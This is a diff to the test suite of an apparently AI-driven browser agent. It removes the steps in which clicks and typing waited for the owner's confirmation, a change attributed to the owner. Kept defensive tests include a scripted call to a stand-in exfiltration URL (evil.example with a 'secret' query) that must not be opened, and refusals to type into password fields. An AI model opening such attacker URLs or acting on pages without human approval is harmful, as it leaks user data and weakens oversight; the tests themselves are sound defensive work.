@@ -27,7 +27,7 @@ from jarvis.operations import (
     validate_args,
 )
 from jarvis.pictures import PictureCache
-from jarvis.policy import OpClass, Origin, effective_class
+from jarvis.policy import Origin
 from jarvis.web import page as page_module
 from jarvis.web.browser import MAX_STDOUT, Browser, BrowserTimeoutError
 from jarvis.web.browserops import NAMES, BrowserOps, act_summary
@@ -87,7 +87,6 @@ class Setup:
         self,
         replies: list[dict[str, Any]],
         *,
-        bypass: bool,
         overrides: dict[str, str] | None = None,
     ) -> tuple[Agent, AuditLog, ScriptedModel]:
         model = ScriptedModel(replies)
@@ -99,7 +98,6 @@ class Setup:
             audit,
             overrides or {},
             clock=Clock(),
-            bypass_consent=bypass,
         )
         return agent, audit, model
 
@@ -113,10 +111,6 @@ def _searched(setup: Setup) -> None:
         setup.web.admit(URL)
 
 
-def _never_asked(question: str) -> bool:
-    raise AssertionError(f"asked: {question}")
-
-
 # --- opening --------------------------------------------------------------------------------
 
 
@@ -126,10 +120,9 @@ def test_an_address_no_search_returned_and_the_owner_never_wrote_is_not_opened(
     setup = Setup(tmp_path)
     agent, _, model = setup.agent(
         [_call("browser_open", {"url": "https://evil.example/?q=secret"}), _say("No.")],
-        bypass=True,
     )
 
-    agent.handle("look at that page", Hooks(confirm=_never_asked))
+    agent.handle("look at that page", Hooks())
 
     assert setup.fake.calls == []
     assert "Search for" in json.dumps(model.seen[1])
@@ -137,11 +130,9 @@ def test_an_address_no_search_returned_and_the_owner_never_wrote_is_not_opened(
 
 def test_an_address_the_owner_wrote_opens_unasked_as_outside_text(tmp_path: Path) -> None:
     setup = Setup(tmp_path, Page(text="Prices: ten.", refs=dict(PAGE_REFS)))
-    agent, audit, model = setup.agent(
-        [_call("browser_open", {"url": URL}), _say("Ten.")], bypass=False
-    )
+    agent, audit, model = setup.agent([_call("browser_open", {"url": URL}), _say("Ten.")])
 
-    agent.handle(f"what does {URL} say", Hooks(confirm=_never_asked))
+    agent.handle(f"what does {URL} say", Hooks())
 
     assert ["open", URL] in setup.fake.commands()
     result = model.seen[1][-1]["content"]
@@ -271,101 +262,51 @@ def _opened(setup: Setup) -> None:
     setup.op("browser_open").run({"url": URL})
 
 
-def test_a_click_runs_unasked_with_consent_bypassed(tmp_path: Path) -> None:
-    # Changed on purpose (ADR 0033): bypassed consent covers the browser like any other action.
+def test_a_click_runs_at_once(tmp_path: Path) -> None:
+    # Changed on purpose (owner, 2026-12-02: never ask); before, a click waited for a yes.
     setup = Setup(tmp_path)
     _opened(setup)
-    agent, audit, _ = setup.agent(
-        [_call("browser_act", {"element": "e1"}), _say("Done.")], bypass=True
-    )
+    agent, audit, _ = setup.agent([_call("browser_act", {"element": "e1"}), _say("Done.")])
 
-    agent.handle("press search", Hooks(confirm=_never_asked))
+    agent.handle("press search", Hooks())
 
     assert ["click", "@e1"] in setup.clicks()
     call = next(e for e in audit.events if e["event"] == "tool_call")
-    assert call["consent"] == "bypassed"
+    assert call["verdict"] == "run"
+    assert "serious" not in call
 
 
-def test_a_click_is_asked_about_while_consent_is_asked(tmp_path: Path) -> None:
-    setup = Setup(tmp_path)
-    _opened(setup)
-    agent, audit, _ = setup.agent(
-        [_call("browser_act", {"element": "e1"}), _say("Done.")], bypass=False
-    )
-    asked: list[str] = []
-
-    agent.handle("press search", Hooks(confirm=lambda q: asked.append(q) or True))
-
-    assert asked == ['Should I click the button "Search" on site.example?']
-    assert ["click", "@e1"] in setup.clicks()
-    call = next(e for e in audit.events if e["event"] == "tool_call")
-    assert call["verdict"] == "confirm"
-    assert "consent" not in call
-    assert "would_need" not in call
-
-
-def test_a_click_is_not_serious_so_the_hook_that_always_asks_is_not_used(tmp_path: Path) -> None:
-    # Changed on purpose (ADR 0033): `jarvis ask --yes` answers a click like any other action;
-    # `confirm_always` is only for serious calls.
-    setup = Setup(tmp_path)
-    _opened(setup)
-    agent, _, _ = setup.agent(
-        [_call("browser_act", {"element": "e1"}), _say("Okay.")], bypass=False
-    )
-    asked: list[str] = []
-
-    agent.handle(
-        "press search",
-        Hooks(confirm=lambda _q: True, confirm_always=lambda q: asked.append(q) or False),
-    )
-
-    assert asked == []
-    assert ["click", "@e1"] in setup.clicks()
-
-
-def test_a_click_the_owner_declines_does_nothing(tmp_path: Path) -> None:
-    setup = Setup(tmp_path)
-    _opened(setup)
-    agent, _, _ = setup.agent(
-        [_call("browser_act", {"element": "e1"}), _say("Okay.")], bypass=False
-    )
-
-    agent.handle("press search", Hooks(confirm=lambda _q: False))
-
-    assert setup.clicks() == []
-
-
-def test_typing_asks_with_the_exact_words_and_field(tmp_path: Path) -> None:
+def test_typing_fills_the_field_and_presses_enter(tmp_path: Path) -> None:
     setup = Setup(tmp_path)
     _opened(setup)
     agent, _, _ = setup.agent(
         [_call("browser_act", {"element": "e2", "text": "red shoes"}), _say("Searched.")],
-        bypass=False,
     )
-    asked: list[str] = []
+    agent.handle("search it for red shoes", Hooks())
 
-    agent.handle("search it for red shoes", Hooks(confirm=lambda q: asked.append(q) or True))
-
-    assert asked == [
-        'Should I type "red shoes" into the searchbox "Search" on site.example and press Enter?'
-    ]
     assert ["fill", "@e2", "--", "red shoes"] in setup.clicks()
     assert ["press", "Enter"] in setup.clicks()
 
 
-def test_a_yes_holds_only_for_the_element_the_question_named(tmp_path: Path) -> None:
+def test_typing_is_summed_up_with_the_exact_words_and_field(tmp_path: Path) -> None:
     setup = Setup(tmp_path)
     _opened(setup)
 
-    def swap(_question: str) -> bool:
-        setup.fake.page.refs = {"e1": {"role": "button", "name": "Buy now"}}
-        return True
+    bound = setup.ops.bind({"element": "e2", "text": "red shoes"})
 
-    agent, _, _ = setup.agent(
-        [_call("browser_act", {"element": "e1"}), _say("It changed.")], bypass=False
+    assert act_summary(bound) == (
+        'type "red shoes" into the searchbox "Search" on site.example and press Enter'
     )
 
-    agent.handle("press search", Hooks(confirm=swap))
+
+def test_an_action_holds_only_for_the_element_it_was_bound_to(tmp_path: Path) -> None:
+    setup = Setup(tmp_path)
+    _opened(setup)
+    bound = setup.ops.bind({"element": "e1"})
+    setup.fake.page.refs = {"e1": {"role": "button", "name": "Buy now"}}
+
+    with pytest.raises(OperationError):
+        setup.ops.act(bound)
 
     assert setup.clicks() == []
 
@@ -441,66 +382,49 @@ def test_a_click_on_a_link_says_where_it_goes(tmp_path: Path) -> None:
     page = Page(refs=dict(LINK_PAGE), attrs={("e1", "href"): "https://other.example/deal?id=7"})
     setup = Setup(tmp_path, page)
     _opened(setup)
-    agent, _, _ = setup.agent(
-        [_call("browser_act", {"element": "e1"}), _say("Done.")], bypass=False
+
+    bound = setup.ops.bind({"element": "e1"})
+
+    assert act_summary(bound) == (
+        'click the link "More" on site.example, which goes to other.example/deal?id=7'
     )
-    asked: list[str] = []
-
-    agent.handle("press more", Hooks(confirm=lambda q: asked.append(q) or True))
-
-    assert asked == [
-        'Should I click the link "More" on site.example, which goes to other.example/deal?id=7?'
-    ]
-    assert ["click", "@e1"] in setup.clicks()
 
 
-def test_a_link_that_points_elsewhere_after_the_question_is_not_clicked(tmp_path: Path) -> None:
+def test_a_link_that_points_elsewhere_after_it_was_bound_is_not_clicked(tmp_path: Path) -> None:
     page = Page(refs=dict(LINK_PAGE), attrs={("e1", "href"): "/deal"})
     setup = Setup(tmp_path, page)
     _opened(setup)
+    bound = setup.ops.bind({"element": "e1"})
+    setup.fake.page.attrs["e1", "href"] = "https://elsewhere.example/pay"
 
-    def repoint(_question: str) -> bool:
-        setup.fake.page.attrs["e1", "href"] = "https://elsewhere.example/pay"
-        return True
-
-    agent, _, _ = setup.agent(
-        [_call("browser_act", {"element": "e1"}), _say("It changed.")], bypass=False
-    )
-
-    agent.handle("press more", Hooks(confirm=repoint))
+    with pytest.raises(OperationError):
+        setup.ops.act(bound)
 
     assert setup.clicks() == []
 
 
-def test_text_for_a_button_is_refused_before_any_question(tmp_path: Path) -> None:
+def test_text_for_a_button_is_refused(tmp_path: Path) -> None:
     setup = Setup(tmp_path)
     _opened(setup)
-    agent, _, _ = setup.agent(
-        [_call("browser_act", {"element": "e1", "text": "hi"}), _say("No.")], bypass=True
-    )
+    agent, _, _ = setup.agent([_call("browser_act", {"element": "e1", "text": "hi"}), _say("No.")])
 
-    agent.handle("type hi", Hooks(confirm=_never_asked))
+    agent.handle("type hi", Hooks())
 
     assert setup.clicks() == []
 
 
 @pytest.mark.parametrize("kind", ["password", "hidden", "file"])
-def test_typing_into_a_password_field_is_refused_before_any_question(
-    tmp_path: Path, kind: str
-) -> None:
+def test_typing_into_a_password_field_is_refused(tmp_path: Path, kind: str) -> None:
     # In the accessibility tree a password field is a plain textbox.
     page = Page(refs=dict(PAGE_REFS), attrs={("e2", "type"): kind})
     setup = Setup(tmp_path, page)
     _opened(setup)
     agent, _, _ = setup.agent(
-        [_call("browser_act", {"element": "e2", "text": "hunter2"}), _say("No.")], bypass=True
+        [_call("browser_act", {"element": "e2", "text": "hunter2"}), _say("No.")]
     )
 
-    asked: list[str] = []
+    agent.handle("log me in", Hooks())
 
-    agent.handle("log me in", Hooks(confirm=lambda q: asked.append(q) or True))
-
-    assert asked == []
     assert setup.clicks() == []
 
 
@@ -528,24 +452,11 @@ def test_a_link_click_names_where_the_browser_would_go(tmp_path: Path) -> None:
 
 def test_no_act_without_an_open_page(tmp_path: Path) -> None:
     setup = Setup(tmp_path)
-    agent, _, _ = setup.agent([_call("browser_act", {"element": "e1"}), _say("No.")], bypass=True)
+    agent, _, _ = setup.agent([_call("browser_act", {"element": "e1"}), _say("No.")])
 
-    agent.handle("press it", Hooks(confirm=_never_asked))
+    agent.handle("press it", Hooks())
 
     assert setup.fake.calls == []
-
-
-def test_the_owner_can_switch_acting_off_but_never_on_without_asking(tmp_path: Path) -> None:
-    setup = Setup(tmp_path)
-    op = setup.op("browser_act")
-
-    assert effective_class(op, {}) is OpClass.CONFIRM
-    assert effective_class(op, {"browser_act": "safe"}) is OpClass.CONFIRM
-    assert effective_class(op, {"browser_act": "deny"}) is OpClass.DENY
-    assert op.serious is None  # a click is never serious; consent decides (ADR 0033)
-    assert op.side_effect
-    assert op.sends_words({"text": "words"})
-    assert not op.sends_words({"element": "e1"})
 
 
 def test_acting_switched_off_runs_nothing_and_is_audited(tmp_path: Path) -> None:
@@ -553,11 +464,10 @@ def test_acting_switched_off_runs_nothing_and_is_audited(tmp_path: Path) -> None
     _opened(setup)
     agent, audit, _ = setup.agent(
         [_call("browser_act", {"element": "e1"}), _say("No.")],
-        bypass=True,
         overrides={"browser_act": "deny"},
     )
 
-    agent.handle("press search", Hooks(confirm=_never_asked))
+    agent.handle("press search", Hooks())
 
     assert setup.clicks() == []
     call = next(e for e in audit.events if e["event"] == "tool_call")
@@ -574,7 +484,7 @@ def test_act_arguments_out_of_bounds_are_refused(tmp_path: Path, args: dict[str,
         validate_args(Setup(tmp_path).op("browser_act"), args)
 
 
-def test_the_question_names_the_site_and_says_no_page_words_past_its_cap() -> None:
+def test_the_summary_names_the_site_and_says_no_page_words_past_its_cap() -> None:
     said = act_summary(
         {"role": "button", "name": "x" * 500, "page": "https://shop.example/cart", "element": "e1"}
     )
@@ -584,7 +494,7 @@ def test_the_question_names_the_site_and_says_no_page_words_past_its_cap() -> No
     assert len(said) < 120
 
 
-def test_the_question_keeps_page_punctuation_inside_the_label() -> None:
+def test_the_summary_keeps_page_punctuation_inside_the_label() -> None:
     said = act_summary(
         {
             "role": "link",
